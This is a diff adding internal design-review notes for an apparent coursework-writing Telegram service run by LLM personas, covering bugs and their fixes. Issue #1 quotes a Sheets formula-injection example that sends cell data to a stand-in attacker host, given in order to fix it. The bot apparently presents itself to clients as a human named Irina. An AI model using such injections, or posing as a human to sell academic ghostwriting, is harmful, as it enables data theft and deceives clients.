@@ -1,0 +1,1463 @@
+# Known design issues — internal/control bot & related flow
+
+Found during a design review of `bot/control_bot.py`, `bot/agent.py`, `bot/scheduler.py`,
+`bot/db.py`, `bot/sheets.py`. Ordered roughly by severity.
+
+## 1. Google Sheets formula injection — FIXED
+
+`bot/sheets.py:41` and `bot/sheets.py:80/83` write rows with
+`value_input_option="USER_ENTERED"` — Sheets evaluates any cell starting with
+`=`, `+`, `-`, or `@` as a formula. `topic`, `deadline`, `originality`,
+`methodics`, `wishes` are all raw client free-text (collected by the LLM via
+`update_order`, ultimately typed by the client in chat) written straight into
+the row with no sanitization. A client typing something like
+`=HYPERLINK("http://evil.example/"&A1,"see file")` as their "тема" becomes a
+live formula the moment a staffer opens that row.
+
+**Fix:** switch to `value_input_option="RAW"`, or prefix any value starting
+with `=+-@` with a leading `'` before writing.
+
+**Applied:** `bot/sheets.py` now has `_sanitize_cell()`, applied to every
+client-controlled free-text field (`username`, `work_type`, `topic`,
+`deadline`, `originality`, `methodics`, `wishes`) before it's written to the
+row — prefixes with `'` if the value starts with `=+-@\t\r`.
+
+## 2. Payment screenshots leak to workers — FIXED
+
+Workers are deliberately blinded from client identity/money
+(`_format_order`'s worker branch, `bot/control_bot.py:95`). But
+`_download_attachment` (`bot/agent.py:393`) saves *every* client attachment —
+including the payment screenshot sent alongside "I paid" — into the same
+`data/uploads/<persona>/<chat_id>/` folder that `_uploaded_files()`
+(`bot/control_bot.py:123`) reads wholesale. That folder's contents get
+bundled into the new-order broadcast (all subscribed workers) and into
+`/myorders` → "📎 Файлы" (available to whoever claimed the order, worker or
+admin). The `payment_proof_paths` split that's supposed to keep the
+screenshot admin-only (`bot/control_bot.py:373`) only affects what the
+payment-review notice attaches — it doesn't remove the file from the shared
+folder. A screenshot showing recipient name/phone/partial card number ends
+up reachable by a plain worker.
+
+**Fix:** route proof images to a separate admin-only directory instead of
+the shared uploads folder (or filter them out of `_uploaded_files`).
+
+**Applied:** `bot/agent.py` now has `PAYMENT_PROOFS_DIR` (`data/payment_proofs/`)
+and `_move_payment_proofs()`, called from `_tool_confirm_payment_sent` right
+after the vision-analysis check. Screenshot images are moved out of
+`data/uploads/<persona>/<chat_id>/` into the new admin-only directory before
+`session["payment_proof_paths"]` is set, so `_uploaded_files()` in
+`control_bot.py` (used by the new-order broadcast and `/myorders` → "📎
+Файлы") no longer sees them. Admins still get them via the existing
+`payment_proof_paths` attachment in the payment-review notice.
+
+## 3. `/deliver` silently drops files sent as a Telegram album — FIXED
+
+`_deliver` (`bot/control_bot.py:716`) matches on the message carrying the
+`/deliver <ID>` text and calls `event.message.download_media()` once. When a
+worker selects multiple files and Telegram groups them into an album, only
+the message with the caption matches that regex handler — the other grouped
+files arrive as separate `NewMessage` events with no command text, match
+nothing, and are silently dropped with no error shown to the worker.
+`deliverable_paths` being modeled as a list implies multi-file support, but
+in practice only one file per `/deliver` call is reliably captured.
+
+**Fix:** handle grouped media (Telethon album/grouped_id) explicitly, or at
+minimum document that each file needs its own separate `/deliver` message.
+
+**Applied:** extracted the validation/save logic of `/deliver` and `/reply`
+into shared `_deliver_core()` / `_reply_core()` (`bot/control_bot.py`), which
+take a *list* of messages instead of one. The `NewMessage` handlers now skip
+any message that's part of an album (`event.message.grouped_id is not
+None`); a new `events.Album()` handler picks those up instead, finds the
+`/deliver`/`/reply` caption via Telethon's built-in `event.raw_text` (which
+already searches all messages in the group for the one with text), and
+passes all of `event.messages` through so every file in the album gets
+downloaded and appended to `deliverable_paths`/`worker_reply_paths`. Fixed
+for both `/deliver` and `/reply` since they shared the exact same
+single-message bug.
+
+## 4. No de-provisioning path for staff — FIXED
+
+`/add_writer` exists; there's no `/remove_writer` or equivalent. Revoking
+someone (left, fired, added by mistake) requires hand-editing the `staff`
+SQLite table or the `.env` list + restart. Anyone added via `/add_writer`
+stays authorized indefinitely, with no in-bot way to see or manage the
+current staff list.
+
+**Fix:** add `/remove_writer` and a `/list_staff` (admin-only) command.
+
+**Applied:** added `db.remove_staff()` (deletes the `staff` row) and two
+admin-only commands in `control_bot.py`: `/remove_writer` (prompts for a
+`@username` or numeric ID, same two-step conversational pattern as
+`/add_writer`, via a new `_awaiting_writer_removal` pending-state set) and
+`/list_staff` (shows the static `.env` admin/worker IDs alongside everyone
+added dynamically via `/add_writer`, with their role). Both are on the
+admin menu keyboard now. Static `.env`-listed staff still require a manual
+`.env` edit + restart, as noted in the command's own reply text.
+
+## 5. Two admins can race each other on the same review — FIXED
+
+Both admins get their own copy of every delivery/reply review card, and
+`_apply_approve_deliverable` / `_apply_reject_deliverable`
+(`bot/control_bot.py:214`, `223`) don't check the other admin's prior
+action before applying. If admin A approves right as the client-facing
+scheduler fires (sends the payment link), and admin B rejects moments
+later, the DB gets reset and the worker is told to redo it — but the client
+has already been told the work is ready, with nothing sent to walk that
+back. `/claim` has an atomic lock for exactly this kind of race; review
+decisions don't.
+
+**Fix:** guard approve/reject with a check on current `deliverable_approved`
+/ review state, and notify the other admin when their action is overridden.
+
+**Applied:** all four functions (`_apply_approve_deliverable`,
+`_apply_reject_deliverable`, `_apply_approve_reply`, `_apply_reject_reply`)
+now check the order is still actually pending review before acting —
+`status == "in_progress" and delivered_at` for deliveries (once the
+scheduler relays it, status moves on), `worker_replied_at` for replies (the
+scheduler clears it after relaying) — and refuse with a clear "already
+handled by someone else / already sent to the client" message otherwise.
+Approve additionally refuses if `deliverable_approved`/`worker_reply_approved`
+is already `True`. If a reject overrides a prior approval that hadn't been
+sent yet, the *other* admin now gets a message explaining their approval was
+just reversed, instead of the action silently vanishing. The same
+still-pending check was added to the "📝 Заменить файл" replacement-file flow
+for consistency, since it has the identical race.
+
+## 6. In-memory two-step admin flows don't survive a restart — FIXED
+
+`_awaiting_writer_username` / `_awaiting_reject_reason` /
+`_awaiting_replacement_file` (`bot/control_bot.py:38-48`) are plain
+process-local dicts, not persisted. Restart the control bot between step 1
+("send me the reason/username/file") and the admin's follow-up message, and
+the pending state is silently lost — the next message just falls through
+with no error or reminder.
+
+**Fix:** persist pending-input state (e.g. a small table keyed by
+admin_telegram_id), or at least warn on startup / reply with an error if a
+message doesn't match any known state instead of silently no-oping.
+
+**Applied:** added a `pending_admin_input` table (`bot/db.py`) keyed by
+`telegram_id`, storing `kind` (`add_writer` / `remove_writer` /
+`reject_delivery` / `reject_reply` / `replace_delivery` / `replace_reply`)
+and an optional `order_id`, with `set_pending_admin_input` /
+`get_pending_admin_input` / `clear_pending_admin_input`. All four trigger
+points in `control_bot.py` (`/add_writer`, `/remove_writer`, the reject and
+replace callbacks) now write there instead of into a module-level dict, and
+`_catch_pending_admin_input` reads/branches on `db.get_pending_admin_input`
+instead of checking four separate in-memory structures. A restart mid-flow
+no longer loses the admin's place.
+
+## 7. Final-payment release can't be undone — FIXED
+
+Acknowledged trade-off in the README (payments aren't bank-verified in real
+time), but worth stating precisely: `confirm_payment_sent`
+(`bot/agent.py:527`) sends the deliverable file to the client in the same
+turn the model accepts the client's claim of having paid. `/pause_payment`
+afterward can freeze the *order*, but the file is already out — there's no
+recall once it's sent.
+
+**Fix:** none obvious without changing the business model (e.g. requiring
+proof-of-payment before the file send, not just before continuing to
+collect the balance) — flagged for awareness, not necessarily to be "fixed."
+
+**Applied:** introduced a staging status `awaiting_final_release`.
+`_tool_confirm_payment_sent` (`bot/agent.py`) no longer returns the file in
+the same turn — it just moves the order into this status. A new
+`scheduler.check_final_release` sends the file on the *next* scheduler tick
+(same ~60s cadence as the rest of the system), and — critically — skips any
+session that's `paused`. This gives an admin a real window: the existing
+payment-review notice still fires, and `/pause_payment` during that window
+now actually stops the release (it didn't before, since the file was already
+gone). Once `/resume_payment` clears the pause, the next tick releases it.
+Updated the `confirm_payment_sent` tool description and the
+`awaiting_final_payment`/new `awaiting_final_release` system-prompt stage
+instructions so the model stops telling the client the file is attached
+"with this message" — it no longer is. Also removed the now-dead
+`pending_files`/`deliverable_paths`-in-tool-result plumbing in
+`_process_message`, since no tool returns that anymore.
+
+Note: this narrows the window from "none" to "about one scheduler tick" (up
+to ~60s, plus however long the admin takes to react to the payment-review
+notice) — it does not make final-payment fraud impossible, since the
+underlying trust-on-word model (per README) is unchanged.
+
+## 8. No content screening on relayed files — FIXED
+
+Nothing checks file type/size on what flows client → worker (methodics) or
+worker → admin → client (deliverable). A malicious or compromised worker
+account could attach anything, and if an admin approves without opening it,
+it goes out to the client under the trusted persona account's name.
+
+**Fix:** basic extension/size allowlist at minimum; consider AV scanning if
+this is a real threat model concern.
+
+**Applied:** added `ALLOWED_FILE_EXTS` (images + common office/document/
+archive formats) and `MAX_FILE_SIZE_BYTES` (50 MB) plus `_file_rejection_reason()`
+in `bot/agent.py`, checked against Telethon's file metadata (`.ext`/`.size`)
+*before* downloading, so a rejected file never touches disk. Wired into:
+client attachments (`_download_attachment`/`_extract_text_and_file` in
+agent.py — a rejection is surfaced to the model as a note so it can
+politely ask the client for a different file, keeping the single-voice
+conversation design intact, rather than the bot replying directly);
+`/deliver` and `/reply` (`_deliver_core`/`_reply_core` in control_bot.py,
+covering both the plain and album paths); and the admin's "📝 Заменить файл"
+replacement flow. Not a security scan — just an allowlist/size gate against
+obviously-wrong file types (executables, scripts, etc.) riding along as a
+"methodics" or "deliverable" file.
+
+## 9. Silent Google Sheets / DB drift — FIXED
+
+`sync_order_to_sheet` (`bot/agent.py:427`) wraps the Sheets call in a bare
+`except Exception: logger.exception(...)`. If the Sheets API fails or gets
+rate-limited, the spreadsheet quietly stops tracking reality with nothing
+surfaced to staff. SQLite (what the bot acts on) and the Sheet (what
+staff/finance look at) can diverge indefinitely with no alert.
+
+**Fix:** surface repeated sync failures to admins (e.g. via the control
+bot), or at least track a "last successful sync" timestamp somewhere
+visible.
+
+**Applied:** added a single-row `sheet_sync_state` table (`bot/db.py`)
+tracking `last_success_at`/`last_failure_at`/`consecutive_failures`/
+`last_error`/`admin_alerted`. `sync_order_to_sheet` records every attempt's
+outcome via `db.record_sheet_sync_result`. `control_bot.py`'s main loop now
+also runs `_check_sheet_sync_health` each tick, which messages all admins
+once (not every tick) after 3 consecutive failures, and resets on the next
+success — so a Sheets outage gets surfaced instead of only living in logs.
+
+---
+
+Found during a second design review (pre-demo pass), cross-referencing
+`bot/scheduler.py`, `bot/agent.py`, `bot/control_bot.py`, `bot/db.py` against
+the invariants the README and earlier fixes above claim to guarantee. Ordered
+roughly by severity.
+
+## 10. Scheduler ignores `paused` in 3 of its 4 client-facing checks — FIXED
+
+The entire point of pause/escalation is "the bot goes silent in this chat
+until an admin resolves it" (README "Правки и эскалация", and the comment on
+`agent.handle_manual_admin_message`). `_process_message` (`bot/agent.py:1004`)
+correctly checks `session["paused"]` before replying to an *incoming* client
+message. But the scheduler also messages clients proactively on its own tick,
+and only one of its four checks respects the flag:
+
+- `check_final_release` (`bot/scheduler.py:124`) — checks `if
+  session["paused"]: continue`. Added specifically for #7 above.
+- `check_silence` (`bot/scheduler.py:53`) — no paused check.
+- `check_deliveries` (`bot/scheduler.py:69`) — no paused check.
+- `check_correction_replies` (`bot/scheduler.py:151`) — no paused check.
+
+`paused` and a client-facing status (`in_progress`, `quoted`, etc.) are fully
+independent fields — nothing stops both being true at once (`escalate_to_admin`
+and `/pause` only ever set `paused`, never touch `status`). So a chat can be
+mid-escalation, with an admin actively and manually handling a dispute, while
+its order independently sits `in_progress` with an approved delivery —
+`check_deliveries` will still auto-send "please pay the remainder" into that
+same paused chat, on top of whatever the admin is saying. Same risk for a
+20-hour silence nudge or a worker's approved correction reply going out
+mid-pause. This directly contradicts the "bot doesn't answer over the admin"
+guarantee stated everywhere else in this codebase.
+
+**Fix:** add `if session["paused"]: continue` to `check_silence`,
+`check_deliveries`, and `check_correction_replies`, matching
+`check_final_release`.
+
+**Applied:** added the same `if session["paused"]: continue` guard to all
+three loops (`bot/scheduler.py`, `check_silence`, `check_deliveries`,
+`check_correction_replies`), right where `check_final_release` already had
+it. `check_payment_pause_notices` is deliberately left unguarded — it *is*
+the mechanism that tells the client about the pause/resume itself, so it must
+fire regardless of `paused`.
+
+## 11. Payment-screenshot leak (#2) reopens when the screenshot and "I paid" land in separate debounce batches — FIXED
+
+The #2 fix moves payment-proof images out of the shared uploads folder — but
+only the images present in `attachment_paths` at the *exact* moment
+`confirm_payment_sent` runs (`bot/agent.py:701-715`). `attachment_paths` is
+scoped to the current debounce batch (`DEBOUNCE_SECONDS=30`,
+`bot/agent.py:965`).
+
+In real usage, a client very often sends the screenshot and the confirming
+text as two separate Telegram messages more than 30s apart. Whichever one
+lands in a *later* batch — after `confirm_payment_sent` already fired and
+flipped the status away from `awaiting_prepayment`/`awaiting_final_payment` —
+never gets moved: it just sits in `data/uploads/<persona>/<chat_id>/`, the
+exact folder `_uploaded_files()` bundles wholesale into the new-order
+broadcast, `/myorders` → "📎 Файлы", and correction relays
+(`bot/control_bot.py:155-159`). Same leak as #2, reached via timing instead of
+the code path that fix patched — and per #12 below, not even a one-time leak
+once it happens.
+
+**Fix:** when `confirm_payment_sent` runs, don't rely solely on the current
+batch's `attachment_paths` — also scan the client's upload folder for
+recent/unmoved images (or track "unconfirmed images sent this order" on the
+session) and move those too.
+
+**Applied:** moved the capture out of `confirm_payment_sent` entirely.
+`agent._payment_proof_window_open(session)` defines the window during which
+an incoming image should be treated as a payment screenshot rather than an
+ordinary attachment: the whole `awaiting_prepayment`/`awaiting_final_payment`
+wait, *and* a bit further — while a claim is outstanding (`payment_claim_at`
+set) and the order hasn't reached `completed` yet — so a screenshot sent as a
+follow-up *after* the client already said "перевёл" is still covered, not
+just one sent before or with it. `agent._capture_payment_proof_images()` runs
+on every debounce batch from `_process_message` (before the tool-calling
+loop, and before the `paused` early-return, since the leak risk doesn't
+depend on pause state), and moves any image present in that batch into
+`PAYMENT_PROOFS_DIR` immediately, appending to `session["payment_proof_paths"]`
+instead of overwriting it. `_tool_confirm_payment_sent` no longer receives or
+moves `attachment_paths` at all — it just reads the already-accumulated
+`session["payment_proof_paths"]` for the vision check. `payment_proof_paths`
+is now explicitly reset to `[]` at the start of each new payment-wait window
+(`_tool_request_prepayment` and `scheduler.check_deliveries`), so a screenshot
+from the prepayment claim doesn't bleed into the final-payment claim's review
+card. Note: the vision auto-check still only runs from inside
+`confirm_payment_sent` itself, so a screenshot arriving *after* that tool call
+already ran is still moved out of the shared folder (the actual leak this
+issue is about) but won't get an automatic vision annotation — acceptable,
+since the admin still sees it via `payment_proof_paths` on the review card.
+
+## 12. Client upload folder is keyed by `(persona, chat_id)` only, not by order — FIXED
+
+`UPLOADS_DIR / persona / str(chat_id)` (`bot/agent.py:521`) has no order
+component — unlike `DELIVERABLES_DIR`, which is explicitly
+`.../persona/order_id` (`bot/control_bot.py:498`). `start_new_order` never
+clears or rotates this folder, so every file a client has ever sent — across
+every past order, including any screenshot that leaked per #11 — keeps
+getting re-bundled into every future broadcast, `/myorders`, and correction
+relay for that chat_id, indefinitely. A worker picking up this client's 3rd
+order sees files from orders 1 and 2 mixed in with no way to tell which is
+which.
+
+**Fix:** scope the uploads directory by order_id the same way deliverables
+already are, and/or filter `_uploaded_files()` to files newer than the
+current order's creation time.
+
+**Applied:** took the time-filter route rather than restructuring the
+upload-folder layout (the folder already exists and is written mid-order,
+before an order_id even exists, so it can't be keyed by order_id the way
+`DELIVERABLES_DIR` is). Added a new session field `order_started_at`
+(`bot/db.py` `_SESSION_EXTRA_COLUMNS`), stamped once on a client's very first
+message and re-stamped every time `_tool_start_new_order` resets the session
+for the next order (`bot/agent.py`). `control_bot._uploaded_files()` now
+takes an optional `since` timestamp and skips any file whose mtime predates
+it; every call site (`_format_order`, the new-order broadcast, correction
+relay, `/myorders`, the payment-review card's "other files" count, and the
+"📎 Файлы" callback) now passes the session's own `order_started_at`. A
+session with no stamp yet (pre-existing data) falls back to unfiltered, same
+as before.
+
+## 13. Referral discount is "once per client per persona", not "once per client ever" — FIXED
+
+`has_used_referral_discount(persona, chat_id)` (`bot/db.py:334`) filters on
+`persona=? AND chat_id=?`. `chat_id` is the client's own Telegram user ID,
+which is the same regardless of which of the two persona accounts (Ирина or
+Альберт) they're messaging. So the same physical client can claim the
+referral discount once through Ирина and once through Альберт — contradicting
+the README's "даётся клиенту не больше одного раза за всё время."
+
+**Fix:** drop `persona` from the lookup (and from `archive_order`'s
+uniqueness assumptions) so reuse is checked per `chat_id` alone.
+
+**Applied:** `db.has_used_referral_discount()` now takes only `chat_id` and
+drops `persona` from the `WHERE` clause. `agent._resolve_discount_type()`
+dropped its now-unused `persona_key` parameter accordingly (both call sites
+in `_tool_save_order`/`_tool_request_prepayment` updated). `archive_order`
+itself is untouched — it still records `persona` per archived order (useful
+for the order-history summary shown in the system prompt, which stays
+persona-scoped on purpose), only the reuse *check* is now persona-agnostic.
+
+## 14. No follow-up or visibility for orders stuck awaiting payment — FIXED
+
+`check_silence` only nudges statuses `quoted`/`discount_offered`
+(`bot/scheduler.py:54`). A client who received prepayment or final-payment
+requisites and then went silent gets no automated nudge, and isn't surfaced
+on any admin dashboard (`/orders`, `/active`, `/escalations`, `/payments` all
+key off different statuses) — the only way to notice is checking the Google
+Sheet by hand.
+
+**Fix:** extend the silence-nudge statuses to include
+`awaiting_prepayment`/`awaiting_final_payment`, and/or add a dashboard
+category for "quoted or invoiced, no client response in N hours."
+
+**Applied:** did both. `scheduler.check_silence` now iterates
+`_SILENCE_NUDGE_TEXT_BY_STATUS` (`quoted`/`discount_offered` → the existing
+`NUDGE_TEXT`, `awaiting_prepayment`/`awaiting_final_payment` → a new
+`PAYMENT_SILENCE_NUDGE_TEXT` asking whether the transfer went through/whether
+they need help) instead of a hardcoded two-status list — same
+`SILENCE_NUDGE_HOURS`/`nudged_at` mechanism as before, just a wider net and a
+status-appropriate message. Separately, added `db.list_stalled_quotes_and_invoices()`
+(all four statuses, across every persona) and a new admin-only "⏳ Ждём
+клиента" category in the `/start` menu (`control_bot.py` `_MENU_CATEGORIES`),
+plus a count in the admin dashboard summary — so a stalled quote/invoice is
+now visible in-bot, not just in the Sheet.
+
+## 15. Minor / awareness only
+
+- No WAL mode or busy-timeout on the shared SQLite file (`bot/db.py:85-88`),
+  while three separate processes (`run_irina.py`, `run_albert.py`,
+  `run_control.py`) write to it concurrently. Low risk at demo volume, but a
+  real contention source under load — a failed write here isn't tracked the
+  way Sheets failures are (#9). **Applied (pre-deploy):** `db._connect()` now
+  sets `PRAGMA journal_mode=WAL` and `timeout=30` (Python's default busy
+  timeout was 5 s, not none). Backups must therefore use `sqlite3 .backup`
+  (`deploy/backup.sh`), not a plain file copy. Write failures are still not
+  tracked the way Sheets failures are.
+- `/start`-menu pagination (`bot/control_bot.py:1220-1230`) indexes into a
+  freshly re-fetched list on every click; if the underlying set changes
+  between page-render and item-click, the wrong item can render. Harmless in
+  practice since action buttons still carry the real `order_id`, just a
+  possible "list shifted under me" display glitch.
+
+## 16. LLM announces price calculation but never calls `calculate_price` — conversation dead-ends — FIXED
+
+Found via a live end-to-end test: drove the real Irina userbot (`run_irina.py`)
+through Telegram Desktop as a simulated client asking for a "курсовая по
+экономике, дедлайн через неделю", then supplied topic, page count and
+uniqueness % across several turns. All 4 required fields (тип, тема, срок,
+оригинальность) were collected correctly via `update_order`. The system
+prompt (`bot/agent.py:474-476`) says: once those 4 fields are known, call
+`calculate_price` first, then relay its result to the client. Instead, Kimi
+K2 replied with plain text — "Сейчас посчитаю точную стоимость по прайсу для
+курсовой работы." — with `tool_calls: False` (confirmed by inspecting the
+stored `messages` JSON in `data/bot.db`). Since `handle_message`'s tool loop
+(`bot/agent.py:1081-1117`) only runs within a single incoming-message event
+and breaks as soon as the model returns plain text, nothing continues the
+promised calculation. The session is left stuck at `status: "collecting"`,
+`price: NULL` indefinitely.
+
+This reproduced on a second attempt: nudging with "Ну, так сколько выходит?"
+got a reply ("Сейчас быстро всё посчитаю, секунду.") that again had
+`tool_calls: False` and again never called `calculate_price`. Not a one-off
+sampling fluke — a real customer hits a dead end here, twice in a row, with
+no path to recovery short of the admin noticing and intervening manually.
+
+**Fix attempt #1 (prompt only) — insufficient.** Added an explicit rule to the
+system prompt (`bot/agent.py:474-483`) forbidding "сейчас посчитаю"-style
+narration and demanding the tool be called in the same turn. Restarted Irina
+and continued the *same* live session: it stalled again with the exact same
+pattern ("Сейчас быстро всё посчитаю, секунду.", `tool_calls: False`).
+Prompt-only compliance is not reliable enough for this model on this path.
+
+**Fix attempt #2 (code-level guard, targeted at calculate_price only) —
+insufficient, exposed a second bug.** Added a guard in the tool loop
+(`bot/agent.py:1093-1150`): when a text-only reply matches calculation
+language (regex on "посчита|сосчита|вычисл|считаю") and all 4 required
+fields are already in `collected` and `session["price"]` is still `None`,
+inject a corrective user-role message and force one more loop iteration
+instead of sending the stall line. Restarting and retesting, the guard
+correctly did NOT fire — but that's because it uncovered a **second,
+broader instance of the same underlying bug**: `collected` was missing
+`originality` even though the client had already stated "70% по
+Антиплагиат.ВУЗ" and Irina had visibly acknowledged it in text
+("Отлично, 70% по Антиплагиат.ВУЗ — это стандартное требование..."). She
+never actually called `update_order` to persist it — the identical
+narrate-instead-of-call failure, just on a different tool. Explicitly
+restating the field to her ("Напомню: оригинальность — 70%...") triggered
+a *fourth* stall in the same conversation, still `tool_calls: False`, still
+not recording it.
+
+**Conclusion:** this is not a `calculate_price`-specific bug and not
+reliably fixable by prompting alone — Kimi K2 has a systemic tendency, at
+least on this pricing/data-collection path, to narrate an action in plain
+text instead of invoking the corresponding tool, for any tool
+(`update_order`, `calculate_price`, presumably `save_order` too, untested).
+A narrowly-scoped guard (checking one specific tool's stall language) will
+keep missing sibling cases the same way this one did. Needs a genuinely
+general fix — see the handoff prompt below for the next attempt.
+
+**Fix handoff prompt** (for a fresh session/agent to pick this up):
+
+> In `bot/agent.py`, the `handle_message` tool-calling loop (around line
+> 1093) sometimes lets Kimi K2 return plain text that *narrates* an action
+> ("сейчас посчитаю", "записала", "отлично, учла") instead of actually
+> calling the corresponding tool (`update_order`, `calculate_price`,
+> `save_order`) in that same turn. A targeted regex-based guard for
+> `calculate_price` alone (already in the code) is not enough — the same
+> failure mode also hits `update_order` (confirmed: a client-stated
+> `originality` value was verbally acknowledged but never persisted,
+> corrupting `collected` and making the calculate_price guard's own
+> precondition permanently false). Fix this generally, not per-tool. Two
+> directions to evaluate: (1) if the Kimi/Moonshot API supports forcing
+> tool use (an OpenAI-style `tool_choice="required"` or equivalent) when the
+> server-side state indicates a tool call is clearly warranted (e.g. the
+> client's last message plausibly supplies a missing required field, or all
+> required fields are already known and price hasn't been calculated yet),
+> prefer that — it moves enforcement to the API instead of guessing from
+> text. (2) Otherwise, generalize the existing code-level retry guard: when
+> a plain-text reply doesn't end in a genuine clarifying question AND the
+> server-side state (`collected`, `session["price"]`) doesn't reflect what
+> the text claims just happened, treat it as a stall for *any* tool, not
+> just calculate_price, and force one corrective loop iteration (already
+> wired for calculate_price at `bot/agent.py:1124-1150` — extend the
+> precondition instead of duplicating it per tool). Test by replaying the
+> exact stuck conversation in `data/bot.db` for persona=irina,
+> chat_id=<test chat> (or a fresh chat) — supply topic/deadline/originality
+> across turns and confirm `update_order` and `calculate_price` both fire
+> with real tool calls, not narration, before the price is ever quoted.
+
+**Fix attempt #3 (applied) — combines both directions from the handoff.**
+Checked whether Moonshot/Kimi's API supports forcing tool use: it does, via
+`tool_choice`, but support is model-dependent —
+`kimi-k3` (the configured default, `KIMI_MODEL` in `.env`) accepts
+`tool_choice="required"`; `kimi-k2.6` and `kimi-k2.7-code` return a 400 error
+for it. `bot/ai_client.chat()` now takes an optional `tool_choice` and, on a
+`BadRequestError` when one was requested, silently retries the same call
+without it — so a future model swap degrades to the old best-effort behavior
+instead of crashing. (Forcing one *specific* named tool,
+`{"type": "function", "function": {"name": ...}}`, turned out to be
+incompatible with `kimi-k3`'s always-on thinking mode per Moonshot's docs, so
+only the "required" form — any tool, model's choice — is used.)
+
+`bot/agent.py`'s loop (`_process_message`) now applies this in two layers
+instead of one price-specific regex:
+- **Proactive:** whenever all 4 required fields are already in `collected`
+  and `session["price"]` is still `None` (status `"collecting"`) —
+  unambiguous per the system prompt, calculate_price/save_order is always the
+  next step — `tool_choice="required"` is sent on *every* call while that
+  holds, before the model gets a chance to narrate instead of act.
+- **Reactive, general-purpose:** `_PRICE_STALL_RE` became
+  `_ACTION_NARRATION_RE`, broadened from calculation-only wording
+  ("посчита…") to also catch update_order/save_order narration ("запиш…",
+  "зафиксир…", "учл…", "оформля…"). Any plain-text reply that doesn't end in
+  a genuine question (`_ends_with_question`) and either matches that regex or
+  falls under the price-pending case above now triggers one forced
+  `tool_choice="required"` retry — for any tool, not just calculate_price —
+  instead of the old single-tool nudge-and-hope-it-listens retry.
+
+**Verified against the real stuck conversation.** Replayed the exact
+persona=irina test-chat session from `data/bot.db` (on a throwaway
+copy) with a scripted fake model reproducing the real narration text
+("Все данные у меня есть. Считаю точную стоимость…", the actual stored
+transcript) and asserting on `tool_choice` at each step. Confirmed: the
+narration is caught and forced into a real `update_order` call that finally
+persists `originality`; the newly-complete `collected` then proactively
+forces `calculate_price` and `save_order`; only once `session["price"]` is
+actually set does the model regain a free (non-forced) turn to reply with
+the quote. No more silent stall, and no infinite forced-retry loop once the
+state genuinely no longer warrants one.
+
+**Verified live, 2026-09-26**, against the real Irina userbot and the real
+Kimi API (not the scripted mock above) — restarted `run_irina.py` and, as a
+"client" (a second Telegram account, driven via computer-use through the
+already-open `Riley Sanchez` chat that was left in the exact stuck state from
+the original 2026-09-25 test), sent a follow-up message. The bug reproduced
+first, live, verbatim: `kimi-k3` replied "Поняла, 70% минимальный порог — всё
+записано.\n\nСчитаю точную стоимость по прайсу..." with no tool call
+(`plain_text_reply ... tool_choice=None price_pending=False nudge_sent=False`
+— logged via new per-call logging added during this verification, see the
+`tool_call`/`plain_text_reply` log lines in `_process_message`). The guard
+caught it on the very next turn: forced `tool_choice='required'`, and the
+model complied — `collected` finally got `originality`
+(`tool_call ... name=update_order args={..., 'originality': '70% по
+Антиплагиат.ВУЗ (минимальный порог)', ...}`), immediately followed by
+`calculate_price` and, still forced (price still unset after calculate_price
+alone), `save_order` (`price=8000`). The client received the real quote
+("Заказ зафиксирован: ... — **8000 рублей**") and `data/bot.db` persisted
+`status=quoted, price=8000, collected` with `originality` present — the exact
+field that silently vanished in the original bug report. No further forced
+retries fired once state no longer warranted one (`nudge_sent=True` stayed
+consumed for the rest of the turn).
+
+This same live run also surfaced a separate, real issue — see #19.
+
+## 17. Telethon MTProto connection is unstable on this machine — multi-minute silent gaps
+
+Also found during the same live test. Once `run_irina.py` was running, the
+Telethon connection repeatedly dropped with `WinError 121: The semaphore
+timeout period has expired`, roughly every ~2 minutes, each time triggering
+Telethon's automatic reconnect (usually recovering within seconds, sometimes
+taking 5+ failed attempts over ~1-2 minutes). At least once during testing
+the connection appeared to go silently unresponsive for over 4 minutes with
+no reconnect attempts logged at all, no errors — just nothing — before it
+picked back up and processed a queued client message. `control_bot.log` shows
+the same `WinError 121` pattern from an earlier session (2026-09-24) that
+ended in an unrecovered crash after 5 failed reconnection attempts.
+
+This is very likely local network/environment instability (aggressive
+NAT/firewall connection timeout, or Telegram MTProto being throttled/requiring
+a proxy — common when connecting from Russia) rather than a bug in the bot's
+own code, but it directly causes missed or badly-delayed replies to real
+clients, on top of issue #16's dead-end. Worth checking whether the
+production deployment target (this machine, or wherever it's actually
+hosted) needs a proxy/VPN for a stable long-lived MTProto connection.
+
+**Applied (partial):** the confirmed failure mode — Telethon giving up
+after its default 5 reconnection attempts and raising `ConnectionError` out
+of `run_until_disconnected()`, silently killing the whole process (this is
+exactly what's in `control_bot.log` from 2026-09-24) — is fixed in both
+`bot/userbot.py` (`run_persona`) and `bot/control_bot.py`
+(`run_control_bot`): `TelegramClient(..., connection_retries=None)` makes
+Telethon retry indefinitely instead of giving up, and both entry points now
+wrap `client.start()` / `client.run_until_disconnected()` in an outer
+`while True` retry loop with a 5s backoff, so even if the connection dies in
+some way that isn't already covered, the process reconnects instead of
+exiting. **Not fixed:** the underlying network instability itself (still
+environment/ISP-dependent) and the "connected but silently not receiving
+updates for minutes" case observed once during testing — no active
+liveness probe was added, since forcing a reconnect from inside the
+scheduler risks resolving Telethon's `disconnected` future and causing the
+exact premature-exit this fix was meant to prevent, given the current
+single-client structure. Would need a more careful redesign (e.g. a
+liveness check that only forces a reconnect via a safe public API path) if
+that scenario turns out to be common rather than a one-off.
+
+## 18. Possible duplicate greeting on first contact — unconfirmed
+
+Noticed in passing in the pre-existing 2026-09-15 test thread with Irina: two
+distinct greeting/clarifying messages were sent back to back, a minute apart
+("Добрый день! Меня зовут Ирина 😊 Подскажите, по какой работе у вас
+вопрос — курсовая, диплом, реферат или что-то другое?" at 8:55 PM, then a
+differently-worded "Добрый день, меня зовут Ирина! ... Мы делаем курсовые,
+дипломы, магистерские, статьи, рефераты, отчёты по практике, презентации и
+эссе." at 8:56 PM). Not reproduced during this session's live test (only ever
+sent once per incoming message here), and the two messages are worded
+differently enough that it might not be a duplicate-send bug at all — could
+be two separate real test messages from that earlier session. Flagging for
+awareness only; would need a dedicated repro (e.g. two rapid-fire client
+messages within the debounce window) to confirm.
+
+## 19. Kimi API rate limit crashes a turn unhandled — client gets zero reply, message is lost — FIXED
+
+Found while live-verifying the #16 fix against the real `kimi-k3` API
+(2026-09-26): a normal successful turn needs several back-to-back tool calls
+(`update_order` → `calculate_price` → `save_order` → final text reply, plus
+any forced retries from #16's guard) — already 3-4 calls within seconds. This
+particular Moonshot account is capped at **3 requests/minute organization-
+wide**. The `openai` SDK's own built-in auto-retry on 429 waited under a
+second between attempts — far too short for a per-*minute* cap — and gave up
